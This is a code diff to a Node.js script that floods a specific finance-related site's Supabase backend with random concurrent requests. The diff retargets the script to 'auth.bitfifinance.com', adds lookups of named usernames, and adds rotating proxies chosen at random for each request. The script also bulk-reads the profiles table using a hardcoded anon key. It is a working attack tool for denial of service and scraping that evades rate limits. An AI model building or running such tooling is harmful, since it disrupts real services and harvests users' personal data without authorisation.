@@ -1,5 +1,5 @@
 const ANON = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InV1bHRxZWZ3YWxoeHZtY3l6aWhsIiwicm9sZSI6ImFub24iLCJpYXQiOjE3ODk2MzA5ODAsImV4cCI6MjEwNTIwNjk4MH0.4eaBFBavT2k89Aveykx9i9NwRM-pF-KpDDXtBnWHJx4';
-const BASE = 'https://uultqefwalhxvmcyzihl.supabase.co';
+const BASE = 'https://auth.bitfifinance.com';
 
 const args = process.argv.slice(2);
 let shard = 0;
@@ -31,7 +31,10 @@ const HDR_AUTH = {
 const RPC = [
   ['/rest/v1/rpc/sponsor_lookup', '{"p_username":"BitFi"}'],
   ['/rest/v1/rpc/sponsor_card', '{"p_username":"BitFi"}'],
-  ['/rest/v1/rpc/my_network_member_search', '{"p_query":"a","p_limit":50}'],
+  ['/rest/v1/rpc/sponsor_lookup', '{"p_username":"levisco"}'],
+  ['/rest/v1/rpc/sponsor_card', '{"p_username":"levisco"}'],
+  ['/rest/v1/rpc/sponsor_lookup', '{"p_username":"elsanto"}'],
+  ['/rest/v1/rpc/email_domain_allowed', '{"p_email":"a@gmail.com"}'],
 ];
 const TABLES = [
   '/rest/v1/profiles?select=*&limit=1000',
@@ -42,15 +45,29 @@ const TABLES = [
 ];
 const AUTH = ['settings', 'password', 'jwks'];
 
+const fs = await import('node:fs');
+let dispatchers = [];
+{
+  let list = (process.env.PROXY_LIST || '').split(/[,\s]+/).filter(Boolean);
+  if (!list.length) { try { list = fs.readFileSync(new URL('./proxies.txt', import.meta.url), 'utf8').split(/[,\s]+/).filter(Boolean); } catch {} }
+  if (!list.length && process.env.PROXY) list = [process.env.PROXY];
+  if (list.length) {
+    try { const { ProxyAgent } = await import('undici'); dispatchers = list.map((p) => new ProxyAgent(p)); } catch (e) { console.log('[proxyerr] ' + (e && e.message)); }
+  }
+  console.log(`[proxy] count=${dispatchers.length}`);
+}
+function pickDispatcher() { return dispatchers.length ? dispatchers[Math.floor(Math.random() * dispatchers.length)] : undefined; }
+
+
 function rnd(n) { return Math.floor(Math.random() * n); }
 
 function build() {
   const r = Math.random();
-  if (r < 0.55) {
+  if (r < 0.70) {
     const [path, body] = RPC[rnd(RPC.length)];
     return { kind: 'rpc', url: BASE + path, opt: { method: 'POST', headers: { ...HDR_RLS, 'Content-Type': 'application/json' }, body } };
   }
-  if (r < 0.85) {
+  if (r < 0.90) {
     const path = TABLES[rnd(TABLES.length)];
     return { kind: 'table', url: BASE + path, opt: { method: 'GET', headers: { ...HDR_RLS, Prefer: 'count=exact' } } };
   }
@@ -80,7 +97,7 @@ async function one() {
   const req = build();
   const sig = AbortSignal.any([stopAC.signal, AbortSignal.timeout(TIMEOUT_MS)]);
   try {
-    const res = await fetch(req.url, { ...req.opt, signal: sig });
+    const res = await fetch(req.url, { ...req.opt, signal: sig, dispatcher: pickDispatcher() });
     try { await res.text(); } catch { /* ignore body read errors */ }
     const s = res.status;
     const add = (o) => { o.sent++; o[req.kind]++; };
